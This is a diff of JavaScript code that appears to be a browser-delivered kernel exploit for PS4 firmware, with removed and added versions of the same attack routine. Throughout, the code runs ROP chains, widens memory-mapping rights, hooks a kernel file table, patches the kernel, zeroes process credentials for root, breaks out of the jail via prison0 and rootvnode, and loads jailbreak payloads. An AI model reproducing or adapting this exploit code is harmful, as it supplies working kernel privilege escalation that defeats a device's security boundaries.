-    if (!inHeap(file) || !inText(ops)) {
-      say("    handles implausible -- nothing written"); STATE.retry = true; sc(S.close, probe); return false;
-    }
-
-    let sane = 0;
-    for (let k = 0; k < 10; k++) if (inText(qAt(ftab, k * 8))) sane++;
-    if (sane < 6) { say("    operation table unusable, " + sane + " of 10"); sc(S.close, probe); return false; }
-
-    let r2b = -1;
-    if (!merged) {
-      r2b = shot.take(function (c) {
-        c.slot(kat(K.swap_rbp));
-        c.save_rax(note.at);
-        c.slot(kat(K.swap_rbp));
-        c.load_rax(note.at);
-        c.follow(0);
-        c.follow(-0x148);
-        c.gad("load8");
-        c.follow(0x168);
-        c.gad("load8");
-        walkLoop(c);
-      }, 0x1000 + reach * 0x100);
-      say("[3b] address space walked, chain="
-          + (r2b === null ? ("null -- " + shot.why) : r2b));
-      if (!ran(r2b)) {
-        say("    the chain did not run -- the hole was refilled with a real object");
-        STATE.retry = true;
-        sc(S.close, probe);
-        return false;
-      }
-    }
-
-    let hit = null, walked = 0;
-    for (let k = 0; k < reach; k++) {
-      const from = qAt(maps, k * TUNE.stride + 0x20);
-      const upto = qAt(maps, k * TUNE.stride + 0x28);
-      if (from.low === 0 && from.hi === 0 && upto.low === 0 && upto.hi === 0) break;
-      if (upto.hi - from.hi > 0x100) break;
-      walked = k + 1;
-      const above = from.hi < hostPage.hi || (from.hi === hostPage.hi && from.low <= hostPage.low);
-      const below = hostPage.hi < upto.hi || (hostPage.hi === upto.hi && hostPage.low < upto.low);
-      if (above && below) { hit = k; break; }
-    }
-    if (hit === null) { say("[4] no mapping covers the host page, " + walked + " walked"); sc(S.close, probe); return false; }
-    if (hit === 0) { say("[4] the host page is the first mapping -- cannot address it"); sc(S.close, probe); return false; }
-
-    const rights = maps.dv.getUint32(hit * TUNE.stride + 0x5c, true);
-    const locked = maps.dv.getUint32(hit * TUNE.stride + 0x88, true);
-    const here = qAt(maps, (hit - 1) * TUNE.stride + 0x08);
-    const now = rights % 256, ceiling = Math.floor(rights / 256) % 256;
-
-    say("[4] mapping " + hit + " at " + text(here) + " rights=0x" + now.toString(16)
-        + " ceiling=0x" + ceiling.toString(16));
-    if (locked % 2 === 1 || !inHeap(here) || now === 0 || ceiling === 0
-        || Math.floor(now / 4) % 2 !== 1) {
-      say("    not the mapping we want -- nothing written"); sc(S.close, probe); return false;
-    }
-
-    let widened = rights;
-    if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
-
-    const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
-    const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
-    pokeAt(ftab, 0x18, hostFree);
-
-    const r3 = shot.take(function (c) {
-      c.put(plus(here, 0x5c), wRights.at, 4);
-      c.put(plus(file, 0x08), wTable.at, 8);
-    });
-    say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
-    if (!ran(r3)) { say("    chain did not run -- kernel untouched"); STATE.retry = true; sc(S.close, probe); return false; }
-
-    if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
-      say("    page did not turn writable -- not calling into it"); sc(S.close, probe); return false;
-    }
-    const boot = unhex(BOOTSTRAP);
-    wrbuf(hostFree, boot);
-    if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
-      say("    bootstrap did not stick"); sc(S.close, probe); return false;
-    }
-
-    const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
-    const before = sc(S.mprotect, v(m1.lo, m1.hi), 0x4000, 7).i32;
-    sc(S.ioctl, probe, 0xC0000000 + (8 * 0x10000) + (97 * 0x100) + 1, alloc(64).at);
-    const m2 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
-    const after = sc(S.mprotect, v(m2.lo, m2.hi), 0x4000, 7).i32;
-
-    const k = openRing0(hostFree);
-    const thread = (before !== 0 && after === 0) ? k.thread() : null;
-    const gated = thread !== null && inHeap(thread);
-
-    if (!(gated && k.write_v(plus(file, 0x08), ops))) {
-      const wOld = alloc(16); pokeAt(wOld, 0, ops);
-      shot.take(function (c) { c.put(plus(file, 0x08), wOld.at, 8); });
-    }
-    sc(S.close, probe);
-
-    if (before === 0 || after !== 0) {
-      say("[6] kernel unchanged, rwx " + before + " before and " + after + " after -- "
-          + shot.fired + " shots used");
+      walkLoop(c);
+    }, 0x1000 + reach * 0x100);
+    say("[3b] address space walked, chain="
+        + (r2b === null ? ("null -- " + shot.why) : r2b));
+    if (!ran(r2b)) {
+      say("    " + label + ": hole missed on address space walk (apm)");
+      STATE.retry = true;
       return false;
     }
-    say("[6] kernel patched, rwx is open -- " + shot.fired + " shots used");
-
-    if (!gated) { say("[7] the gate did not answer"); return false; }
-    const base2 = k.base();
-    if (!base2 || !same(base2, kbase)) {
-      say("[7] the gate reports " + (base2 ? text(base2) : "nothing")
-          + ", the leak said " + text(kbase));
-      return false;
-    }
-    say("[7] gate is live, thread " + text(thread));
-
-    const failOut = function (why) {
-      say(why);
-      try {
-        const p0 = k.read_v(plus(thread, 0x08));
-        const f0 = p0 && k.read_v(plus(p0, 0x48));
-        const o0 = f0 && k.read_v(f0);
-        if (o0 && inHeap(o0)
-            && teardown(k, kbase, o0, shot.devs, shot.queues, hostFree))
-          say("handles defused after the failure -- page ready");
-        else
-          say("handles not defused after failure -- keep page open or use Play");
-      } catch (e) {
-        say("teardown threw: " + ((e && e.message) || e));
-      }
-      return false;
-    };
-
-    if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
-    let done = 0, failed = null;
-    for (let i = 0; i < PATCHES.length; i++) {
-      const bytes = unhex(PATCHES[i][1]);
-      const got = k.read(kat(PATCHES[i][0]), bytes.length);
-      if (got && sameBytes(got, bytes)) done++; else failed = failed || PATCHES[i][2];
-    }
-    say("[8] " + done + " of " + PATCHES.length + " kernel patches in place"
-        + (failed ? (" -- first missing: " + failed) : ""));
-    if (done < PATCHES.length) { return failOut("     refusing to go on with a half patched kernel"); }
-
-    const proc = k.read_v(plus(thread, 0x08));
-    const fdt = proc && k.read_v(plus(proc, 0x48));
-    const ofs = fdt && k.read_v(fdt);
-    if (!ofs || !inHeap(ofs)) { return failOut("[9] descriptor table unreadable"); }
-
-    const ucred = proc && k.read_v(plus(proc, 0x40));
-    if (!ucred || !inHeap(ucred)) { return failOut("[9] no credentials"); }
-
-    const z4 = new Uint8Array([0, 0, 0, 0]);
-    const offs = [0x04, 0x08, 0x0c, 0x14];
-    for (let i = 0; i < offs.length; i++) k.write(plus(ucred, offs[i]), z4);
-    k.write(plus(ucred, 0x10), new Uint8Array([1, 0, 0, 0]));
-
-    const prison0 = k.read_v(kat(K.prison0));
-    if (!prison0 || !inText(prison0)) {
-      return failOut(
-        "[9] prison0 pointer is " + (prison0 ? text(prison0) : "unreadable")
-          + " -- not touching credentials",
-      );
-    }
-    k.write_v(plus(ucred, 0x30), prison0);
-    const caps = new Uint8Array(16); caps.fill(0xff);
-    k.write(plus(ucred, 0x60), caps);
-
-    const rootvnode = k.read_v(kat(K.rootvnode));
-    if (!rootvnode || !inHeap(rootvnode)) { return failOut("[9] rootvnode is not set"); }
-    k.write_v(plus(fdt, 0x10), rootvnode);
-    k.write_v(plus(fdt, 0x18), rootvnode);
-
-    if (sc(S.getuid).i32 !== 0) { return failOut("[9] still not root"); }
-    say("[9] jailbroken, uid 0");
-    notifyPs4("SPGM: Kernel jailbroken!");
-
-    const iface = {
-      base: kbase,
-      curproc: proc,
-      curproc_fd: fdt,
-      curproc_ofiles: ofs,
-      thread: thread,
-      read: function (at, len) {
-        const out = new Uint8Array(len);
-        let got = 0;
-        while (got < len) {
-          const n = Math.min(len - got, STAGE_MAX);
-          const s = k.read(plus(at, got), n);
-          if (!s) return null;
-          out.set(s, got); got += n;
-        }
-        return out;
-      },
-      write: function (at, bytes) {
-        let done2 = 0;
-        while (done2 < bytes.length) {
-          const n = Math.min(bytes.length - done2, STAGE_MAX);
-          if (!k.write(plus(at, done2), bytes.subarray(done2, done2 + n))) return false;
-          done2 += n;
-        }
-        return true;
-      },
-      read8: function (at) { return k.read_v(at); },
-      write8: function (at, q) { return k.write_v(at, q); },
-      data_base: kbase,
-    };
-
-    iface.devs = shot.devs;
-    iface.queues = shot.queues;
-    if (ctx.state) ctx.state.afterglow = iface;
-
-    say("[10] kernel interface is live -- " + shot.devs.length + " handles held open");
-
-    iface.defused = teardown(k, kbase, ofs, shot.devs, shot.queues, hostFree);
-    say(iface.defused
-        ? "handles defused -- page ready"
-        : "the handles are NOT defused -- keep page open");
-
-    const want = (ctx.params && ctx.params.get("payload"));
-    const mode = (ctx.params && ctx.params.get("mode")) || "";
-    if (want !== "") {
-      iface.payload = (mode === "goldhen")
-        ? await loadEnabler(want || "goldhen.bin", k, kbase, hostFree)
-        : await loadPayload(want || "hen.bin");
-    }
-    say("done -- jailbroken, rwx open, syscall 11 is a kexec gate"
-        + (iface.payload ? ", enabler running" : ""));
-    return iface;
-  } finally {
-    shot.closeQueuedDevs();
-    clearKeepAlive();
   }
+
+  /* ---- the mapping that covers the host page --------------------------- */
+
+  let hit = null, walked = 0;
+  for (let k = 0; k < reach; k++) {
+    const from = qAt(maps, k * TUNE.stride + 0x20);
+    const upto = qAt(maps, k * TUNE.stride + 0x28);
+    if (from.low === 0 && from.hi === 0 && upto.low === 0 && upto.hi === 0) break;
+    if (upto.hi - from.hi > 0x100) break;
+    walked = k + 1;
+    const above = from.hi < hostPage.hi || (from.hi === hostPage.hi && from.low <= hostPage.low);
+    const below = hostPage.hi < upto.hi || (hostPage.hi === upto.hi && hostPage.low < upto.low);
+    if (above && below) { hit = k; break; }
+  }
+  if (hit === null) { say("[4] no mapping covers the host page, " + walked + " walked (apm)"); return false; }
+  if (hit === 0) { say("[4] the host page is the first mapping (apm)"); return false; }
+
+  const rights = maps.dv.getUint32(hit * TUNE.stride + 0x5c, true);
+  const locked = maps.dv.getUint32(hit * TUNE.stride + 0x88, true);
+  const here = qAt(maps, (hit - 1) * TUNE.stride + 0x08);
+  const now = rights % 256, ceiling = Math.floor(rights / 256) % 256;
+
+  say("[4] mapping " + hit + " at " + text(here) + " rights=0x" + now.toString(16)
+      + " ceiling=0x" + ceiling.toString(16));
+  if (locked % 2 === 1 || !inHeap(here) || now === 0 || ceiling === 0
+      || Math.floor(now / 4) % 2 !== 1) {
+    say("    not the mapping we want (apm)"); return false;
+  }
+
+  /* ---- widen it, take over the file, run the bootstrap ----------------- */
+
+  let widened = rights;
+  if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
+
+  const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
+  const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
+  pokeAt(ftab, 0x18, hostFree);
+
+  const r3 = shot.take(function (c) {
+    c.put(plus(here, 0x5c), wRights.at, 4);
+    c.put(plus(file, 0x08), wTable.at, 8);
+  });
+  say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
+  if (!ran(r3)) { say("    " + label + ": chain did not run (apm)"); STATE.retry = true; return false; }
+
+  if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
+    say("    page did not turn writable (apm)"); return false;
+  }
+  const boot = unhex(BOOTSTRAP);
+  wrbuf(hostFree, boot);
+  if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
+    say("    bootstrap did not stick (apm)"); return false;
+  }
+
+  const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
+  const before = sc(S.mprotect, v(m1.lo, m1.hi), 0x4000, 7).i32;
+  sc(S.ioctl, probe, 0xC0000000 + (8 * 0x10000) + (97 * 0x100) + 1, alloc(64).at);
+  const m2 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
+  const after = sc(S.mprotect, v(m2.lo, m2.hi), 0x4000, 7).i32;
+
+  const k = openRing0(hostFree);
+  const thread = (before !== 0 && after === 0) ? k.thread() : null;
+  const gated = thread !== null && inHeap(thread);
+
+  if (!(gated && k.write_v(plus(file, 0x08), ops))) {
+    const wOld = alloc(16); pokeAt(wOld, 0, ops);
+    shot.take(function (c) { c.put(plus(file, 0x08), wOld.at, 8); });
+  }
+  sc(S.close, probe);
+
+  if (before === 0 || after !== 0) {
+    say("[6] kernel unchanged, rwx " + before + " before and " + after + " after (apm)");
+    return false;
+  }
+  say("[6] kernel patched, rwx is open -- " + shot.fired + " shots used");
+
+  /* ---- everything from here runs through the gate ---------------------- */
+
+  if (!gated) { say("[7] the gate did not answer (apm)"); return false; }
+  const base2 = k.base();
+  if (!base2 || !same(base2, kbase)) {
+    say("[7] the gate reports " + (base2 ? text(base2) : "nothing")
+        + ", the leak said " + text(kbase) + " (apm)");
+    return false;
+  }
+  say("[7] gate is live, thread " + text(thread));
+
+  const failOut = function (why) {
+    say(why + " (apm)");
+    try {
+      const p0 = k.read_v(plus(thread, 0x08));
+      const f0 = p0 && k.read_v(plus(p0, 0x48));
+      const o0 = f0 && k.read_v(f0);
+      if (o0 && inHeap(o0)
+          && teardown(k, kbase, o0, shot.devs, shot.queues, hostFree))
+        say("handles defused after the failure -- apm");
+      else
+        say("the handles are NOT defused -- apm");
+    } catch (e) {
+      say("teardown threw: " + ((e && e.message) || e) + " (apm)");
+    }
+    return false;
+  };
+
+  if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
+  let done = 0, failed = null;
+  for (let i = 0; i < PATCHES.length; i++) {
+    const bytes = unhex(PATCHES[i][1]);
+    const got = k.read(kat(PATCHES[i][0]), bytes.length);
+    if (got && sameBytes(got, bytes)) done++; else failed = failed || PATCHES[i][2];
+  }
+  say("[8] " + done + " of " + PATCHES.length + " kernel patches in place"
+      + (failed ? (" -- first missing: " + failed) : ""));
+  if (done < PATCHES.length) { return failOut("     refusing to go on with a half patched kernel"); }
+
+  const proc = k.read_v(plus(thread, 0x08));
+  const fdt = proc && k.read_v(plus(proc, 0x48));
+  const ofs = fdt && k.read_v(fdt);
+  if (!ofs || !inHeap(ofs)) { return failOut("[9] descriptor table unreadable"); }
+
+  const ucred = proc && k.read_v(plus(proc, 0x40));
+  if (!ucred || !inHeap(ucred)) { return failOut("[9] no credentials"); }
+
+  const z4 = new Uint8Array([0, 0, 0, 0]);
+  const offs = [0x04, 0x08, 0x0c, 0x14];
+  for (let i = 0; i < offs.length; i++) k.write(plus(ucred, offs[i]), z4);
+  k.write(plus(ucred, 0x10), new Uint8Array([1, 0, 0, 0]));
+
+  const prison0 = k.read_v(kat(K.prison0));
+  if (!prison0 || !inText(prison0)) {
+    return failOut("[9] prison0 pointer is " + (prison0 ? text(prison0) : "unreadable"));
+  }
+  k.write_v(plus(ucred, 0x30), prison0);
+  const caps = new Uint8Array(16); caps.fill(0xff);
+  k.write(plus(ucred, 0x60), caps);
+
+  const rootvnode = k.read_v(kat(K.rootvnode));
+  if (!rootvnode || !inHeap(rootvnode)) { return failOut("[9] rootvnode is not set"); }
+  k.write_v(plus(fdt, 0x10), rootvnode);
+  k.write_v(plus(fdt, 0x18), rootvnode);
+
+  if (sc(S.getuid).i32 !== 0) { return failOut("[9] still not root"); }
+  say("[9] jailbroken, uid 0");
+
+  const iface = {
+    base: kbase,
+    curproc: proc,
+    curproc_fd: fdt,
+    curproc_ofiles: ofs,
+    thread: thread,
+    read: function (at, len) {
+      const out = new Uint8Array(len);
+      let got = 0;
+      while (got < len) {
+        const n = Math.min(len - got, STAGE_MAX);
+        const s = k.read(plus(at, got), n);
+        if (!s) return null;
+        out.set(s, got); got += n;
+      }
+      return out;
+    },
+    write: function (at, bytes) {
+      let done2 = 0;
+      while (done2 < bytes.length) {
+        const n = Math.min(bytes.length - done2, STAGE_MAX);
+        if (!k.write(plus(at, done2), bytes.subarray(done2, done2 + n))) return false;
+        done2 += n;
+      }
+      return true;
+    },
+    read8: function (at) { return k.read_v(at); },
+    write8: function (at, q) { return k.write_v(at, q); },
+    data_base: kbase,
+  };
+
+  iface.devs = shot.devs;
+  iface.queues = shot.queues;
+  if (ctx.state) ctx.state.afterglow = iface;
+
+  say("[10] kernel interface is live -- " + shot.devs.length + " handles held open");
+
+  iface.defused = teardown(k, kbase, ofs, shot.devs, shot.queues, hostFree);
+  say(iface.defused
+      ? "handles defused -- this page may close"
+      : "the handles are NOT defused -- do not let this page close");
+
+  const want = (ctx.params && ctx.params.get("payload"));
+  const mode = (ctx.params && ctx.params.get("mode")) || "";
+  if (want !== "") {
+    iface.payload = (mode === "goldhen")
+      ? await loadEnabler(want || "goldhen.bin", k, kbase, hostFree)
+      : await loadPayload(want || "hen.bin");
+  }
+  say("done -- jailbroken, rwx open, syscall 11 is a kexec gate"
+      + (iface.payload ? ", enabler running" : ""));
+  uiBanner("done", "ok", "DONE", 100);
+  return iface;
 }
 
 export async function runAfterglow(ctx, opts) {
   STATE.ctx = ctx;
-  const fw = detectFirmware(ctx);
-  if (!setFirmware(fw)) {
-    say("no kernel stage for firmware " + (fw || "unknown") + " -- refusing");
-    if (fw === "14.04") {
-      showPlayPage(
-        "Firmware 14.04 incompatible",
-        "Firmware 14.04 is not compatible with the current offsets table.",
-        fw
-      );
-    }
+  const max = (opts && opts.tries) || 4;
+
+  if (!setFirmware(ctx.fw)) {
+    ctx.mark("AG", "no kernel stage for firmware " + ctx.fw + " -- apm");
+    uiBanner("apm — firmware non supporté (" + ctx.fw + ")", "bad", "APM", 100);
     return false;
   }
-  const max = (opts && opts.tries) || 4;
-  for (let n = 1; n <= max; n++) {
-    const r = await attempt(ctx, opts);
-    if (r) return r;
-    if (!STATE.retry) {
-      if (fw === "14.04") {
-        showPlayPage(
-          "Firmware 14.04 incompatible",
-          "Execution failed on firmware 14.04.",
-          fw
-        );
-      }
-      return false;
-    }
-    if (n === max) {
-      say("gave up after " + n + " attempts");
-      if (fw === "14.04") {
-        showPlayPage(
-          "Firmware 14.04 incompatible",
-          "All attempts failed on firmware 14.04.",
-          fw
-        );
-      }
-      return false;
-    }
-    say("attempt " + n + " fell short -- going again");
-    await new Promise(function (ok) { setTimeout(ok, 400); });
-  }
-  return false;
-}
 
-if (typeof window !== "undefined") {
-  window.SPGMAfterglow = {
-    probe: probeAfterglow,
-    run: runAfterglow,
-    notify: notifyPs4,
-    showPlayPage: showPlayPage,
-  };
-  window.showPlayPage = showPlayPage;
+  for (let n = 1; n <= max; n++) {
+    try {
+      const r = await attempt(ctx, opts, n, max);
+      if (r) return r;
+      if (!STATE.retry) {
+        say("apm -- stopped on attempt " + n + "/" + max);
+        uiBanner("apm (Attempt " + n + "/" + max + ")", "bad", "APM", 100);
+        return false;
+      }
+      if (n === max) {
+        say("apm -- gave up after " + n + " attempts");
+        uiBanner("apm (Attempt " + n + "/" + max + ")", "bad", "APM", 100);
+        return false;
+      }
+      say("attempt " + n + "/" + max + " failed (apm) -- trying Attempt " + (n + 1) + "/" + max);
+      uiBanner("Attempt " + n + "/" + max + " failed (apm) — retry...", "warn", "RETRY " + (n + 1) + "/" + max, Math.round((n / max) * 100));
+      await new Promise(function (ok) { setTimeout(ok, 400); });
+    } catch (err) {
+      const detail = err && err.message ? (" (" + err.message + ")") : "";
+      say("attempt " + n + "/" + max + " error" + detail + " -- apm");
+      uiBanner("apm" + detail, "bad", "APM", 100);
+      return false;
+    }
+  }
+
+  uiBanner("apm", "bad", "APM", 100);
+  return false;
 }
